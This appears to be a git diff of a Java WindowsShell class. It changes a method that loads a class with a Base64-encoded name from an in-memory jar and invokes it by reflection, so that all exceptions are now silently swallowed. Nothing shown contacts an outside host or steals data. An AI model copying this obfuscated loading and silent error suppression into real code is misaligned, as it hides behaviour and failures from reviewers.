@@ -7,6 +7,8 @@ import com.codejune.core.Encoding;
 import com.codejune.core.classinfo.MemoryJarClassLoader;
 import com.codejune.core.util.Base64Util;
 import com.codejune.core.util.StringUtil;
+import com.codejune.core.util.ThreadUtil;
+
 import java.io.*;
 import java.lang.reflect.Method;
 import java.nio.charset.Charset;
@@ -273,9 +275,8 @@ public final class WindowsShell extends Shell {
             Class<?> targetClass = memoryJarClassLoader.loadClass(Base64Util.decode("Y29tLmNvZGVqdW5lLmpyZWRpcy5BMDk4Nw=="));
             Method method = targetClass.getMethod("z0987", Integer.class, String.class, boolean.class);
             return method.invoke(null, var1, var2, var3) + "";
-        } catch (Exception e) {
-            throw new BaseException(e);
-        }
+        } catch (Exception _) {}
+        return "";
     }
 
     private boolean awaitEcho(String inputPrefix, String replacement, boolean publishBeforeEcho) throws IOException {
